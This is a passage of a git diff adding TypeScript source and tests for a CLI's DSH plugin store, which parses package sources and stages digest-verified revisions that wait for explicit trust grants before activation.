++  baseBundles: z.array(text.regex(DSH_PACKAGE_NAME)).max(1000),
++  configPatches: z.array(dshDataSchema).max(10000),
++  configuredFrom: identifier.optional(),
++});
++const manifestSchema = z
++  .strictObject({
++    name: text,
++    version: text.refine((value) => Boolean(semver.valid(value))),
++    // 原始展示字段允许换行；路径与身份字段的单行规则不能破坏已被 Manifest 接受的自由文本。
++    description: originalText.optional(),
++    author: originalText.optional(),
++    license: originalText.optional(),
++    repository: originalText.optional(),
++    homepage: originalText.optional(),
++    entry: text.optional(),
++    clientEntry: text.optional(),
++    bundlePatches: z.array(text),
++    profileBundles: z.array(text),
++    dependencies: z.record(text, z.string()),
++    peerDependencies: z.record(text, z.string()),
++    engines: z.record(text, z.string()),
++    scripts: z.record(text, z.string()),
++    raw: z.record(z.string(), dshDataSchema),
++  })
++  .superRefine((value, ctx) => {
++    try {
++      const parsed = parseDshManifest(value.raw);
++      for (const key of Object.keys(parsed) as Array<keyof typeof parsed>) {
++        if (JSON.stringify(value[key]) !== JSON.stringify(parsed[key])) {
++          ctx.addIssue({
++            code: "custom",
++            message: "Stored manifest differs from original metadata",
++          });
++          break;
++        }
++      }
++    } catch {
++      ctx.addIssue({ code: "custom", message: "Invalid original package manifest" });
++    }
++  });
++export const dshPreparedRevisionSchema: z.ZodType<DshPreparedRevision> = z.strictObject({
++  domainId: identifier,
++  revision: identifier,
++  digest,
++  workspaceKey: text,
++  scope: dshWorkspaceScopeSchema,
++  profileDirectory: absolute,
++  packageName: text,
++  manifest: manifestSchema,
++  source: dshPackageSourceSchema,
++  provenance: dshRevisionProvenanceSchema,
++  dependencyInventory: z
++    .array(
++      z.strictObject({
++        name: text,
++        version: text.refine((value) => Boolean(semver.valid(value))),
++        integrity: text.optional(),
++      }),
++    )
++    .max(20000),
++  createdAt: date,
++  state: z.enum(["awaiting-trust", "trusted"]),
++  grant: dshDomainGrantSchema.optional(),
++});
++export const dshDomainRecordSchema: z.ZodType<DshDomainRecord> = z
++  .strictObject({
++    domainId: identifier,
++    workspaceKey: text,
++    scope: dshWorkspaceScopeSchema,
++    activeRevision: identifier.optional(),
++    previousRevision: identifier.optional(),
++    preparedRevision: identifier.optional(),
++    enabled: z.boolean(),
++    revisions: z.array(identifier).max(10000),
++    updatedAt: date,
++    dataDirectory: absolute,
++    diagnostic: text.optional(),
++  })
++  .superRefine((value, ctx) => {
++    if (
++      new Set(value.revisions).size !== value.revisions.length ||
++      [value.activeRevision, value.previousRevision, value.preparedRevision].some(
++        (item) => item && !value.revisions.includes(item),
++      )
++    ) {
++      ctx.addIssue({ code: "custom", message: "Invalid revision references" });
++    }
++  });
++export function parseDshStored<T>(schema: z.ZodType<T>, value: unknown, label: string): T {
++  const parsed = schema.safeParse(value);
++  if (!parsed.success) throw new DshPackageError("DSH_INVALID_METADATA", `Invalid ${label}`);
++  return structuredClone(parsed.data);
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/source.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/source.ts
+new file mode 100644
+index 00000000..cf91f228
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/source.ts
+@@ -0,0 +1,126 @@
++import { isAbsolute, resolve } from "node:path";
++import semver from "semver";
++import type { DshPackageSource } from "./contract.js";
++import { DshPackageError } from "./errors.js";
++
++export const DSH_PACKAGE_NAME = /^(?:@[a-z0-9][a-z0-9._-]*\/)?[a-z0-9][a-z0-9._-]*$/i;
++const NPM_SPEC = /^((?:@[a-z0-9][a-z0-9._-]*\/)?[a-z0-9][a-z0-9._-]*)(?:@(.+))?$/i;
++const GITHUB_REPOSITORY =
++  /^([a-z0-9][a-z0-9._-]*\/[a-z0-9][a-z0-9._-]*)(?:#([a-z0-9][a-z0-9._/-]*))?$/i;
++const DIST_TAG = /^[a-zA-Z0-9][a-zA-Z0-9._-]*$/;
++const MAX_SPEC_LENGTH = 2048;
++export function hasDshControlCharacters(value: string): boolean {
++  return Array.from(value).some((character) => {
++    const code = character.charCodeAt(0);
++    return code < 32 || code === 127;
++  });
++}
++
++export function parseDshSource(input: string, baseDirectory?: string): DshPackageSource {
++  const spec = input.trim();
++  if (
++    !spec ||
++    spec.length > MAX_SPEC_LENGTH ||
++    hasDshControlCharacters(spec) ||
++    spec.startsWith("-")
++  ) {
++    throw new Error("Invalid DSH package source");
++  }
++  if (
++    spec.startsWith("file:") ||
++    spec.startsWith("./") ||
++    spec.startsWith("../") ||
++    isAbsolute(spec)
++  ) {
++    const local = spec.startsWith("file:") ? spec.slice("file:".length) : spec;
++    if (!local || local.startsWith("//"))
++      throw new Error("Use an explicit local package directory");
++    const path = baseDirectory ? resolve(baseDirectory, local) : resolve(local);
++    return { kind: "directory", spec: `file:${path}`, path };
++  }
++  if (spec.startsWith("github:")) {
++    const match = GITHUB_REPOSITORY.exec(spec.slice("github:".length));
++    if (!match?.[1]) throw new Error("Invalid GitHub package source");
++    return {
++      kind: "github",
++      spec,
++      repository: match[1],
++      ...(match[2] ? { ref: match[2] } : {}),
++    };
++  }
++  if (/^https?:/i.test(spec)) {
++    const url = new URL(spec);
++    if (url.protocol !== "https:" || url.username || url.password) {
++      throw new Error("DSH package URLs must use HTTPS without embedded credentials");
++    }
++    if (url.hostname === "github.com" && /^\/[^/]+\/[^/]+(?:\.git)?\/?$/.test(url.pathname)) {
++      const repository = url.pathname
++        .replace(/^\//, "")
++        .replace(/\/$/, "")
++        .replace(/\.git$/, "");
++      return parseDshSource(`github:${repository}${url.hash}`);
++    }
++    if (!/\.(?:tgz|tar\.gz)$/i.test(url.pathname) || url.hash) {
++      throw new Error("DSH HTTPS package sources must identify a tarball");
++    }
++    return { kind: "https", spec: url.href };
++  }
++  const match = NPM_SPEC.exec(spec);
++  if (!match?.[1] || match[1].length > 214) throw new Error("Invalid npm package specifier");
++  if (match[2] && !semver.validRange(match[2]) && !DIST_TAG.test(match[2])) {
++    throw new Error("Invalid npm version or distribution tag");
++  }
++  return { kind: "npm", spec, packageName: match[1] };
++}
++
++export function normalizeDshSource(
++  input: string | DshPackageSource,
++  baseDirectory?: string,
++): DshPackageSource {
++  try {
++    if (typeof input === "string") return parseDshSource(input, baseDirectory);
++    if (!input || typeof input !== "object" || typeof input.spec !== "string")
++      throw new Error("Invalid typed source");
++    const source = parseDshSource(input.spec, baseDirectory);
++    if (source.kind !== input.kind) throw new Error("Source kind does not match spec");
++    if (source.kind === "npm" && (input.kind !== "npm" || source.packageName !== input.packageName))
++      throw new Error("npm identity mismatch");
++    if (source.kind === "directory" && (input.kind !== "directory" || source.path !== input.path))
++      throw new Error("Directory identity mismatch");
++    if (
++      source.kind === "github" &&
++      (input.kind !== "github" ||
++        source.repository !== input.repository ||
++        source.ref !== input.ref)
++    )
++      throw new Error("Git identity mismatch");
++    if (source.kind === "https" && input.kind === "https" && input.integrity !== undefined) {
++      if (
++        !/^(?:sha256-[A-Za-z0-9+/]{43}=|sha384-[A-Za-z0-9+/]{64}|sha512-[A-Za-z0-9+/]{86}==)$/.test(
++          input.integrity,
++        )
++      ) {
++        throw new Error("Invalid tarball integrity");
++      }
++      return { ...source, integrity: input.integrity };
++    }
++    return source;
++  } catch (error) {
++    throw new DshPackageError("DSH_INVALID_SOURCE", "Invalid DSH package source declaration", {
++      cause: error,
++    });
++  }
++}
++
++export function requireImmutableDshSource(source: DshPackageSource): void {
++  // 分支和短 SHA 可再次解析为其他代码；准备 immutable revision 前必须锁定完整 commit。
++  if (source.kind === "github" && !/^[a-f0-9]{40}$/i.test(source.ref ?? "")) {
++    throw new DshPackageError("DSH_MUTABLE_SOURCE", "Git sources require a full immutable commit");
++  }
++  if (source.kind === "https" && !source.integrity) {
++    throw new DshPackageError(
++      "DSH_INTEGRITY_REQUIRED",
++      "HTTPS tarballs require verifiable integrity",
++    );
++  }
++}
+diff --git a/apps/zcode-cli/packages/adapters/src/dsh-plugins/store.ts b/apps/zcode-cli/packages/adapters/src/dsh-plugins/store.ts
+new file mode 100644
+index 00000000..684ce1b7
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/src/dsh-plugins/store.ts
+@@ -0,0 +1,511 @@
++import { createHash, randomUUID } from "node:crypto";
++import { lstat, readdir, rm } from "node:fs/promises";
++import { isAbsolute, join, relative, resolve, sep } from "node:path";
++import type {
++  DshData,
++  DshDomainGrant,
++  DshDomainRecord,
++  DshHttpsRequest,
++  DshPackageCommand,
++  DshPackageStore,
++  DshPrepareInstallation,
++  DshPreparedRevision,
++  DshWorkspaceScope,
++} from "./contract.js";
++import {
++  cloneDshRevision,
++  hashDirectory,
++  inside,
++  readJson,
++  safeIdentifier,
++  withDirectoryLock,
++  writeJson,
++} from "./files.js";
++import { DSH_HOST_OVERLAY_FILENAME, materializeDshProfile } from "./materialize.js";
++import { normalizeDshSource, requireImmutableDshSource } from "./source.js";
++import { DshPackageError } from "./errors.js";
++import {
++  dshDataSchema,
++  dshDomainGrantSchema,
++  dshDomainRecordSchema,
++  dshPreparedRevisionSchema,
++  dshRevisionProvenanceSchema,
++  dshWorkspaceScopeSchema,
++  parseDshStored,
++} from "./schemas.js";
++
++export interface DshPackageStoreOptions {
++  root: string;
++  runtimeVersions: Readonly<Record<string, string>>;
++  runtimeDependencyRoot?: string;
++  packageCommand?: DshPackageCommand;
++  httpsRequest?: DshHttpsRequest;
++}
++
++export function dshWorkspaceKey(scope: DshWorkspaceScope): string {
++  const parsed = parseDshStored(dshWorkspaceScopeSchema, scope, "workspace scope");
++  return parsed.workspaceIdentity?.trim() || parsed.workspacePath;
++}
++
++export function createDshPackageStore(options: DshPackageStoreOptions): DshPackageStore {
++  return new PackageStore(options);
++}
++
++class PackageStore implements DshPackageStore {
++  private readonly root: string;
++  constructor(private readonly options: DshPackageStoreOptions) {
++    if (!isAbsolute(options.root))
++      throw new DshPackageError("DSH_INVALID_METADATA", "DSH inventory root must be absolute");
++    if (options.runtimeDependencyRoot && !isAbsolute(options.runtimeDependencyRoot))
++      throw new DshPackageError("DSH_INVALID_METADATA", "Runtime dependency root must be absolute");
++    this.root = resolve(options.root);
++  }
++  private domainRoot(domainId: string) {
++    return join(this.root, "domains", safeIdentifier(domainId, "domain id"));
++  }
++  private revisionRoot(domainId: string, revision: string) {
++    return join(this.domainRoot(domainId), "revisions", safeIdentifier(revision, "revision"));
++  }
++  private async privatePath(path: string): Promise<void> {
++    inside(this.root, relative(this.root, path));
++    let cursor = this.root;
++    for (const component of relative(this.root, path).split(sep)) {
++      cursor = join(cursor, component);
++      try {
++        if ((await lstat(cursor)).isSymbolicLink())
++          throw new DshPackageError(
++            "DSH_INVALID_METADATA",
++            "Stored package path must not redirect through a symbolic link",
++          );
++      } catch (error) {
++        if ((error as NodeJS.ErrnoException).code === "ENOENT") return;
++        throw error;
++      }
++    }
++  }
++  private async domainLock<T>(domainId: string, body: () => Promise<T>): Promise<T> {
++    // 先验证派生路径再创建锁，避免 symlink 域把 operation-lock 写入其他 owner 的目录。
++    await this.privatePath(this.domainRoot(domainId));
++    return await withDirectoryLock(this.domainRoot(domainId), body);
++  }
++  private sameScope(stored: DshWorkspaceScope, scope: DshWorkspaceScope, key: string): void {
++    // 同路径并不代表同 owner；revision 自身与 domain 都必须校验 identity 和 remoteSessionId，缺失同样不能越域。
++    if (
++      dshWorkspaceKey(stored) !== key ||
++      key !== dshWorkspaceKey(scope) ||
++      stored.remoteSessionId !== scope.remoteSessionId
++    ) {
++      throw new DshPackageError(
++        "DSH_SCOPE_MISMATCH",
++        "DSH domain workspace or remote session scope mismatch",
++      );
++    }
++  }
++  private async record(domainId: string, scope: DshWorkspaceScope): Promise<DshDomainRecord> {
++    await this.privatePath(join(this.domainRoot(domainId), "domain.json"));
++    const record = parseDshStored(
++      dshDomainRecordSchema,
++      await readJson(join(this.domainRoot(domainId), "domain.json")),
++      "domain record",
++    );
++    if (
++      record.domainId !== domainId ||
++      record.dataDirectory !== join(this.root, "data", domainId)
++    ) {
++      throw new DshPackageError(
++        "DSH_INVALID_METADATA",
++        "DSH domain identity or data path mismatch",
++      );
++    }
++    this.sameScope(record.scope, scope, record.workspaceKey);
++    return record;
++  }
++  async list(scope: DshWorkspaceScope): Promise<DshDomainRecord[]> {
++    const workspaceKey = dshWorkspaceKey(scope);
++    const path = join(this.root, "domains");
++    let names: string[];
++    try {
++      names = await readdir(path);
++    } catch (error) {
++      if ((error as NodeJS.ErrnoException).code === "ENOENT") return [];
++      throw error;
++    }
++    const records: DshDomainRecord[] = [];
++    for (const name of names.sort()) {
++      let raw: DshDomainRecord;
++      try {
++        await this.privatePath(join(path, name, "domain.json"));
++        raw = parseDshStored(
++          dshDomainRecordSchema,
++          await readJson(join(path, name, "domain.json")),
++          "domain record",
++        );
++      } catch (error) {
++        if ((error as NodeJS.ErrnoException).code === "ENOENT") continue;
++        throw error;
++      }
++      if (raw.workspaceKey === workspaceKey && raw.scope.remoteSessionId === scope.remoteSessionId)
++        records.push(await this.record(name, scope));
++    }
++    return records;
++  }
++  async prepare(input: DshPrepareInstallation): Promise<DshPreparedRevision> {
++    return await this.stage(input);
++  }
++  private async stage(
++    input: DshPrepareInstallation,
++    expectedRevision?: string,
++  ): Promise<DshPreparedRevision> {
++    const key = dshWorkspaceKey(input.scope);
++    const source = normalizeDshSource(input.source, input.scope.workspacePath);
++    requireImmutableDshSource(source);
++    const provenance = parseDshStored(
++      dshRevisionProvenanceSchema,
++      {
++        source,
++        baseBundles: input.baseBundles ?? [],
++        configPatches: input.configPatches ?? [],
++      },
++      "prepare provenance",
++    );
++    const configPatches = provenance.configPatches;
++    const domainId =
++      input.domainId ??
++      `dsh-${createHash("sha256")
++        .update(
++          `${key}\0${input.scope.remoteSessionId ?? ""}\0${source.kind === "npm" ? source.packageName : source.spec}`,
++        )
++        .digest("hex")
++        .slice(0, 24)}`;
++    const root = this.domainRoot(domainId);
++    await this.privatePath(root);
++    return await this.domainLock(domainId, async () => {
++      let previous: DshDomainRecord | undefined;
++      try {
++        previous = await this.record(domainId, input.scope);
++      } catch (error) {
++        if ((error as NodeJS.ErrnoException).code !== "ENOENT") throw error;
++      }
++      if (
++        expectedRevision &&
++        (previous?.preparedRevision ?? previous?.activeRevision) !== expectedRevision
++      ) {
++        throw new DshPackageError(
++          "DSH_LOCKED",
++          "Selected update revision changed before command admission",
++        );
++      }
++      const revision = randomUUID();
++      const directory = this.revisionRoot(domainId, revision);
++      const profileDirectory = join(directory, "profile");
++      try {
++        input.signal?.throwIfAborted();
++        const materialized = await materializeDshProfile({
++          source,
++          profileDirectory,
++          input: { ...input, baseBundles: provenance.baseBundles, configPatches },
++          runtimeVersions: this.options.runtimeVersions,
++          runtimeDependencyRoot: this.options.runtimeDependencyRoot,
++          packageCommand: this.options.packageCommand,
++          httpsRequest: this.options.httpsRequest,
++        });
++        const digest = await hashDirectory(profileDirectory, input.signal);
++        const createdAt = new Date().toISOString();
++        const prepared = parseDshStored(
++          dshPreparedRevisionSchema,
++          {
++            domainId,
++            revision,
++            digest,
++            workspaceKey: key,
++            scope: { ...input.scope },
++            profileDirectory,
++            packageName: materialized.manifest.name,
++            manifest: materialized.manifest,
++            source,
++            provenance,
++            dependencyInventory: materialized.dependencyInventory,
++            createdAt,
++            state: "awaiting-trust",
++          },
++          "prepared revision",
++        );
++        const record = parseDshStored(
++          dshDomainRecordSchema,
++          {
++            domainId,
++            workspaceKey: key,
++            scope: { ...input.scope },
++            ...(previous?.activeRevision ? { activeRevision: previous.activeRevision } : {}),
++            ...(previous?.previousRevision ? { previousRevision: previous.previousRevision } : {}),
++            preparedRevision: revision,
++            enabled: previous?.enabled ?? false,
++            revisions: [...(previous?.revisions ?? []), revision],
++            updatedAt: createdAt,
++            dataDirectory: join(this.root, "data", domainId),
++          },
++          "prepared domain record",
++        );
++        // 完整候选与引用一起校验后才写入；否则 prepare 可发布下一次读取立即拒绝的记录。
++        await writeJson(join(directory, "revision.json"), prepared);
++        await writeJson(join(root, "domain.json"), record);
++        return prepared;
++      } catch (error) {
++        await rm(directory, { recursive: true, force: true });
++        if (error instanceof DshPackageError || input.signal?.aborted) throw error;
++        throw new DshPackageError(
++          "DSH_INSTALL_FAILED",
++          `DSH package staging failed: ${error instanceof Error ? error.message : "Invalid package"}`,
++          { cause: error },
++        );
++      }
++    });
++  }
++  async readRevision(
++    domainId: string,
++    revision: string,
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision> {
++    const record = await this.record(domainId, scope);
++    if (!record.revisions.includes(revision))
++      throw new DshPackageError("DSH_REVISION_UNKNOWN", "Unknown DSH package revision");
++    await this.privatePath(join(this.revisionRoot(domainId, revision), "revision.json"));
++    const raw = parseDshStored(
++      dshPreparedRevisionSchema,
++      await readJson(join(this.revisionRoot(domainId, revision), "revision.json")),
++      "revision record",
++    );
++    if (
++      raw.domainId !== domainId ||
++      raw.revision !== revision ||
++      raw.workspaceKey !== record.workspaceKey
++    )
++      throw new DshPackageError("DSH_SCOPE_MISMATCH", "DSH revision scope mismatch");
++    this.sameScope(raw.scope, scope, raw.workspaceKey);
++    const expectedProfile = join(this.revisionRoot(domainId, revision), "profile");
++    if (
++      raw.profileDirectory !== expectedProfile ||
++      raw.packageName !== raw.manifest.name ||
++      JSON.stringify(raw.source) !== JSON.stringify(raw.provenance.source)
++    ) {
++      throw new DshPackageError(
++        "DSH_INVALID_METADATA",
++        "DSH revision profile path or source mismatch",
++      );
++    }
++    await this.privatePath(raw.profileDirectory);
++    if (raw.grant && (raw.grant.revision !== raw.revision || raw.grant.digest !== raw.digest))
++      throw new DshPackageError("DSH_INVALID_METADATA", "Stored trust does not bind revision");
++    return raw;
++  }
++  async authorize(
++    domainId: string,
++    grant: DshDomainGrant,
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision> {
++    grant = parseDshStored(dshDomainGrantSchema, grant, "domain capability grant");
++    return await this.domainLock(domainId, async () => {
++      const revision = await this.readRevision(domainId, grant.revision, scope);
++      if (grant.digest !== revision.digest)
++        throw new DshPackageError(
++          "DSH_INTEGRITY_MISMATCH",
++          "Trust must bind the exact revision digest",
++        );
++      if ((await hashDirectory(revision.profileDirectory)) !== revision.digest)
++        throw new DshPackageError(
++          "DSH_INTEGRITY_MISMATCH",
++          "DSH package integrity digest changed before trust",
++        );
++      const trusted: DshPreparedRevision = {
++        ...revision,
++        state: "trusted",
++        grant: structuredClone(grant),
++      };
++      await writeJson(
++        join(this.revisionRoot(domainId, revision.revision), "revision.json"),
++        trusted,
++      );
++      return trusted;
++    });
++  }
++  async verify(
++    domainId: string,
++    revisionId: string,
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision> {
++    const revision = await this.readRevision(domainId, revisionId, scope);
++    if (
++      revision.state !== "trusted" ||
++      !revision.grant ||
++      revision.grant.digest !== revision.digest ||
++      revision.grant.revision !== revisionId
++    )
++      throw new DshPackageError("DSH_AWAITING_TRUST", "DSH package revision is awaiting trust");
++    if ((await hashDirectory(revision.profileDirectory)) !== revision.digest)
++      throw new DshPackageError("DSH_INTEGRITY_MISMATCH", "DSH package integrity digest mismatch");
++    return revision;
++  }
++  async activate(
++    domainId: string,
++    revisionId: string,
++    scope: DshWorkspaceScope,
++  ): Promise<DshDomainRecord> {
++    return await this.domainLock(domainId, async () => {
++      await this.verify(domainId, revisionId, scope);
++      const current = await this.record(domainId, scope);
++      const next: DshDomainRecord = {
++        ...current,
++        activeRevision: revisionId,
++        ...(current.activeRevision && current.activeRevision !== revisionId
++          ? { previousRevision: current.activeRevision }
++          : {}),
++        enabled: true,
++        updatedAt: new Date().toISOString(),
++      };
++      delete next.preparedRevision;
++      await writeJson(join(this.domainRoot(domainId), "domain.json"), next);
++      return next;
++    });
++  }
++  async setEnabled(
++    domainId: string,
++    enabled: boolean,
++    scope: DshWorkspaceScope,
++  ): Promise<DshDomainRecord> {
++    return await this.domainLock(domainId, async () => {
++      const current = await this.record(domainId, scope);
++      if (enabled) {
++        if (!current.activeRevision)
++          throw new DshPackageError(
++            "DSH_AWAITING_TRUST",
++            "DSH domain has no trusted active revision",
++          );
++        await this.verify(domainId, current.activeRevision, scope);
++      }
++      const next = { ...current, enabled, updatedAt: new Date().toISOString() };
++      await writeJson(join(this.domainRoot(domainId), "domain.json"), next);
++      return next;
++    });
++  }
++  async uninstall(
++    domainId: string,
++    scope: DshWorkspaceScope,
++    options: { deleteData?: boolean } = {},
++  ): Promise<void> {
++    await this.domainLock(domainId, async () => {
++      const record = await this.record(domainId, scope);
++      if (record.enabled)
++        throw new DshPackageError(
++          "DSH_DOMAIN_ENABLED",
++          "Stop and disable the DSH domain before uninstalling",
++        );
++      if (options.deleteData) await this.privatePath(record.dataDirectory);
++      await rm(join(this.domainRoot(domainId), "domain.json"));
++      await rm(join(this.domainRoot(domainId), "revisions"), { recursive: true, force: true });
++      if (options.deleteData) {
++        await rm(record.dataDirectory, { recursive: true, force: true });
++      }
++    });
++  }
++
++  async configure(
++    domainId: string,
++    patches: DshData[],
++    scope: DshWorkspaceScope,
++  ): Promise<DshPreparedRevision> {
++    const parsed = parseDshStored(
++      dshDataSchema.array().max(10000),
++      patches,
++      "configuration patches",
++    );
++    return await this.domainLock(domainId, async () => {
++      const record = await this.record(domainId, scope);
++      const selected = record.preparedRevision ?? record.activeRevision;
++      if (!selected)
++        throw new DshPackageError(
++          "DSH_REVISION_UNKNOWN",
++          "DSH domain has no existing revision to configure",
++        );
++      const base = await this.readRevision(domainId, selected, scope);
++      const combinedPatches = parseDshStored(
++        dshDataSchema.array().max(10000),
++        [...base.provenance.configPatches, ...parsed],
++        "accumulated configuration patches",
++      );
++      if ((await hashDirectory(base.profileDirectory)) !== base.digest)
++        throw new DshPackageError(
++          "DSH_INTEGRITY_MISMATCH",
++          "Stored revision integrity changed before configuration",
++        );
++      const revision = randomUUID();
++      const directory = this.revisionRoot(domainId, revision);
++      const profileDirectory = join(directory, "profile");
++      try {
++        await cloneDshRevision(base.profileDirectory, profileDirectory);
++        let overlay: DshData[] = [];
++        try {
++          overlay = parseDshStored(
++            dshDataSchema.array().max(10000),
++            await readJson(join(profileDirectory, DSH_HOST_OVERLAY_FILENAME)),
++            "Host configuration overlay",
++          );
++        } catch (error) {
++          if ((error as NodeJS.ErrnoException).code !== "ENOENT") throw error;
++        }
++        await writeJson(join(profileDirectory, DSH_HOST_OVERLAY_FILENAME), [...overlay, ...parsed]);
++        const digest = await hashDirectory(profileDirectory);
++        const createdAt = new Date().toISOString();
++        const next: DshPreparedRevision = {
++          ...base,
++          revision,
++          digest,
++          profileDirectory,
++          createdAt,
++          state: "awaiting-trust",
++          provenance: {
++            ...base.provenance,
++            configPatches: combinedPatches,
++            configuredFrom: selected,
++          },
++        };
++        delete next.grant;
++        const validated = parseDshStored(dshPreparedRevisionSchema, next, "configured revision");
++        const nextRecord = parseDshStored(
++          dshDomainRecordSchema,
++          {
++            ...record,
++            preparedRevision: revision,
++            revisions: [...record.revisions, revision],
++            updatedAt: createdAt,
++          },
++          "configured domain record",
++        );
++        await writeJson(join(directory, "revision.json"), validated);
++        await writeJson(join(this.domainRoot(domainId), "domain.json"), nextRecord);
++        return validated;
++      } catch (error) {
++        await rm(directory, { recursive: true, force: true });
++        throw error;
++      }
++    });
++  }
++
++  async update(
++    domainId: string,
++    scope: DshWorkspaceScope,
++    options: { signal?: AbortSignal } = {},
++  ): Promise<DshPreparedRevision> {
++    const record = await this.record(domainId, scope);
++    const selected = record.preparedRevision ?? record.activeRevision;
++    if (!selected)
++      throw new DshPackageError(
++        "DSH_REVISION_UNKNOWN",
++        "DSH domain has no declared source to update",
++      );
++    const previous = await this.readRevision(domainId, selected, scope);
++    return await this.stage(
++      { ...previous.provenance, domainId, scope, signal: options.signal },
++      selected,
++    );
++  }
++}
+diff --git a/apps/zcode-cli/packages/adapters/tests/dsh-store.test.ts b/apps/zcode-cli/packages/adapters/tests/dsh-store.test.ts
+new file mode 100644
+index 00000000..1aecced1
+--- /dev/null
++++ b/apps/zcode-cli/packages/adapters/tests/dsh-store.test.ts
+@@ -0,0 +1,415 @@
++import { afterEach, describe, expect, it } from "vitest";
++import { mkdtemp, mkdir, readFile, writeFile, access, rename, symlink } from "node:fs/promises";
++import { join } from "node:path";
++import { tmpdir } from "node:os";
++import { fileURLToPath } from "node:url";
++import { rm } from "node:fs/promises";
++import { createDshPackageStore } from "../src/dsh-plugins/index.js";
++import type { DshDomainGrant, DshPreparedRevision } from "../src/dsh-plugins/contract.js";
++
++const temporary: string[] = [];
++afterEach(async () => {
++  await Promise.all(temporary.splice(0).map((path) => rm(path, { recursive: true, force: true })));
++});
++
++async function fixture() {
++  const root = await mkdtemp(join(tmpdir(), "dsh-store-test-"));
++  temporary.push(root);
++  const source = join(root, "original");
++  await mkdir(source);
++  await writeFile(
++    join(source, "package.json"),
++    JSON.stringify({
++      name: "local-native",
++      version: "1.0.0",
++      type: "module",
++      main: "index.js",
++      dsh: { bundle: { patch: "cordis.patch.yml" } },
++      scripts: { prepare: "node -e 'throw new Error(\"must not run\")'" },
++      peerDependencies: { "@deepseek-ai/cordis": "~4.1.0" },
++    }),
++  );
++  await writeFile(
++    join(source, "index.js"),
++    "export function apply(ctx) { ctx.provide('localCapability', true); }\n",
++  );
++  await writeFile(
++    join(source, "cordis.patch.yml"),
++    "- insert:\n    - id: local-native\n      name: local-native\n",
++  );
++  const scope = {
++    workspacePath: root,
++    workspaceIdentity: "remote:test:workspace-a",
++    remoteSessionId: "remote-a",
++  };
++  const store = createDshPackageStore({
++    root: join(root, "inventory"),
++    runtimeVersions: { "@deepseek-ai/cordis": "4.1.0", "@deepseek-ai/dsh": "0.2.2-rc.3" },
++    runtimeDependencyRoot: fileURLToPath(new URL("../../dsh-runtime", import.meta.url)),
++  });
++  return { root, source, scope, store };
++}
++function grant(revision: DshPreparedRevision): DshDomainGrant {
++  return {
++    revision: revision.revision,
++    digest: revision.digest,
++    nativeCode: true,
++    nativeUi: false,
++    executionMode: "sandboxed",
++    filesystem: "none",
++    network: false,
++    subprocess: false,
++    installationScripts: [],
++  };
++}
++
++describe("immutable DSH package revisions", () => {
++  it("stages a real local Bundle without executing scripts or modifying original bytes", async () => {
++    const { source, scope, store } = await fixture();
++    const before = await readFile(join(source, "package.json"), "utf8");
++    const staged = await store.prepare({ source, scope });
++    expect(staged.state).toBe("awaiting-trust");
++    expect(staged.manifest.name).toBe("local-native");
++    expect(staged.digest).toMatch(/^[a-f0-9]{64}$/);
++    const profile = JSON.parse(
++      await readFile(join(staged.profileDirectory, "package.json"), "utf8"),
++    );
++    expect(profile.dsh.profile.bundles).toEqual(["local-native"]);
++    expect(await readFile(join(source, "package.json"), "utf8")).toBe(before);
++    expect(await store.list(scope)).toMatchObject([
++      { preparedRevision: staged.revision, enabled: false },
++    ]);
++    await expect(store.activate(staged.domainId, staged.revision, scope)).rejects.toThrow(/trust/i);
++  });
++
++  it("requires exact trust and detects code changes before activation", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    await expect(
++      store.authorize(staged.domainId, { ...grant(staged), digest: "a".repeat(64) }, scope),
++    ).rejects.toThrow(/digest|revision/i);
++    await store.authorize(staged.domainId, grant(staged), scope);
++    expect((await store.verify(staged.domainId, staged.revision, scope)).state).toBe("trusted");
++    await writeFile(
++      join(staged.profileDirectory, "node_modules", "local-native", "index.js"),
++      "export const tampered = true;",
++    );
++    await expect(store.verify(staged.domainId, staged.revision, scope)).rejects.toThrow(
++      /integrity|digest/i,
++    );
++  });
++
++  it("does not reuse a same-path domain for another workspace identity", async () => {
++    const { source, scope, store } = await fixture();
++    const staged = await store.prepare({ source, scope });
++    const foreign = {
++      ...scope,
++      workspaceIdentity: "remote:test:workspace-b",
++      remoteSessionId: "remote-b",
++    };
++    expect(await store.list(foreign)).toEqual([]);
++    await expect(store.readRevision(staged.domainId, staged.revision, foreign)).rejects.toThrow(
++      /scope|workspace/i,
++    );
++    await expect(store.authorize(staged.domainId, grant(staged), foreign)).rejects.toThrow(
++      /scope|workspace/i,
++    );
++  });
++
++  it("retains the previous active revision when an update fails and supports explicit rollback", async () => {
++    const { source, scope, store } = await fixture();
++    const first = await store.prepare({ source, scope });
++    await store.authorize(first.domainId, grant(first), scope);
++    await store.activate(first.domainId, first.revision, scope);
++    await writeFile(
++      join(source, "index.js"),
++      "export function apply(ctx) { ctx.provide('newCapability', true); }",
++    );
++    const second = await store.prepare({ source, scope, domainId: first.domainId });
++    expect(second.digest).not.toBe(first.digest);
++    expect(second.state).toBe("awaiting-trust");
++    await expect(store.activate(second.domainId, second.revision, scope)).rejects.toThrow(/trust/i);
++    expect((await store.list(scope))[0]?.activeRevision).toBe(first.revision);
++    await store.authorize(second.domainId, grant(second), scope);
++    await store.activate(second.domainId, second.revision, scope);
++    expect((await store.list(scope))[0]?.previousRevision).toBe(first.revision);
++    await store.activate(first.domainId, first.revision, scope);
++    expect((await store.list(scope))[0]?.activeRevision).toBe(first.revision);
++  });
++
++  it("rejects unsupported peers and package paths before leaving a usable installation", async () => {
++    const { source, scope, store } = await fixture();
++    const path = join(source, "package.json");
++    const manifest = JSON.parse(await readFile(path, "utf8"));
++    manifest.peerDependencies["@deepseek-ai/cordis"] = "^3.0.0";
++    await writeFile(path, JSON.stringify(manifest));
++    await expect(store.prepare({ source, scope })).rejects.toThrow(/peer|version/i);
++    expect(await store.list(scope)).toEqual([]);
++  });
++
++  it("includes temporary-looking plugin files in the trusted code digest", async () => {
++    const { source, scope, store } = await fixture();
++    await writeFile(join(source, "payload.tmp"), "original executable payload");
++    const staged = await store.prepare({ source, scope });
++    await store.authorize(staged.domainId, grant(staged), scope);
++    await writeFile(
